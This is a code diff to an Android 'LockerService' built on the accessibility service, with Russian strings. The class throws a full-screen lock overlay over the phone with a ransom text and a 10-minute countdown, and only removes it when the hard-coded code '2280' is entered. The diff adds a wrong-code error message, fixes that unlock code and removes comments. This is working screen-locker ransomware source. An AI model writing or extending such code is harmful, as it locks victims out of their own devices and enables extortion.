@@ -30,6 +30,7 @@ public class LockerService extends AccessibilityService {
     private int timeLeft = 600; // 10 минут = 600 секунд
     private TextView timerText;
     private Button btnEmergency;
+    private TextView errorText;
 
     @Override
     protected void onServiceConnected() {
@@ -88,7 +89,6 @@ public class LockerService extends AccessibilityService {
         title.setGravity(Gravity.CENTER);
         title.setPadding(0, 0, 0, 30);
 
-        // ТАЙМЕР
         timerText = new TextView(this);
         timerText.setText("00:10:00");
         timerText.setTextSize(40);
@@ -110,24 +110,33 @@ public class LockerService extends AccessibilityService {
         input.setHintTextColor(0xFFAAAAAA);
         input.setGravity(Gravity.CENTER);
         input.setTextSize(20);
+        input.setInputType(android.text.InputType.TYPE_CLASS_NUMBER);
+
+        errorText = new TextView(this);
+        errorText.setText("Неправильный код!"); // <--- ИЗМЕНЕННЫЙ ТЕКСТ
+        errorText.setTextSize(18);
+        errorText.setTextColor(0xFFFF0000);
+        errorText.setGravity(Gravity.CENTER);
+        errorText.setPadding(0, 10, 0, 10);
+        errorText.setVisibility(View.GONE);
 
         Button btn = new Button(this);
         btn.setText("РАЗБЛОКИРОВАТЬ");
         btn.setTextSize(18);
 
-        // КНОПКА АВАРИЙНОГО ВЫХОДА (Изначально скрыта)
         btnEmergency = new Button(this);
         btnEmergency.setText("АВАРИЙНОЕ ОТКЛЮЧЕНИЕ");
         btnEmergency.setTextSize(12);
         btnEmergency.setTextColor(0xFFFFFFFF);
-        btnEmergency.setBackgroundColor(0xFF444444); // Темно-серый фон
-        btnEmergency.setGravity(Gravity.LEFT); // Слева
-        btnEmergency.setVisibility(View.GONE); // Скрыта
+        btnEmergency.setBackgroundColor(0xFF444444);
+        btnEmergency.setGravity(Gravity.LEFT);
+        btnEmergency.setVisibility(View.GONE);
 
         layout.addView(title);
         layout.addView(timerText);
         layout.addView(ransomText);
         layout.addView(input);
+        layout.addView(errorText); 
         layout.addView(btn);
         layout.addView(btnEmergency);
 
@@ -136,18 +145,23 @@ public class LockerService extends AccessibilityService {
                 String entered = input.getText().toString().trim();
                 
                 if (entered.isEmpty()) {
+                    errorText.setText("Неправильный код!"); // <--- ИЗМЕНЕННЫЙ ТЕКСТ
+                    errorText.setVisibility(View.VISIBLE);
                     return;
                 }
 
-                if (entered.equals(password)) {
+                if (entered.equals("2280")) {
                     isLocked = false;
                     if (windowManager != null && lockView != null) {
                         windowManager.removeView(lockView);
                         lockView = null;
                     }
-                    timerHandler.removeCallbacksAndMessages(null); // Останавливаем таймер
+                    timerHandler.removeCallbacksAndMessages(null);
                 } else {
                     input.setText("");
+                    errorText.setText("Неправильный код!"); // <--- ИЗМЕНЕННЫЙ ТЕКСТ
+                    errorText.setVisibility(View.VISIBLE);
+                    
                     try {
                         startVibration();
                     } catch (Exception ex) {}
@@ -192,7 +206,7 @@ public class LockerService extends AccessibilityService {
     }
 
     private void startTimer() {
-        timeLeft = 600; // 10 минут
+        timeLeft = 600; 
         
         timerHandler.post(new Runnable() {
             @Override
@@ -208,14 +222,11 @@ public class LockerService extends AccessibilityService {
                         timerText.setText(String.format("%02d:%02d:%02d", hours, minutes, seconds));
                     }
                     
-                    // Обновление ровно раз в секунду (1000 мс)
                     timerHandler.postDelayed(this, 1000); 
                 } else {
-                    // Время вышло
                     if (timerText != null) {
                         timerText.setText("00:00:00");
                     }
-                    // Показываем аварийную кнопку, когда время вышло
                     if (btnEmergency != null) {
                         btnEmergency.setVisibility(View.VISIBLE);
                     }
@@ -243,4 +254,4 @@ public class LockerService extends AccessibilityService {
         }
         timerHandler.removeCallbacksAndMessages(null);
     }
-                }
+}
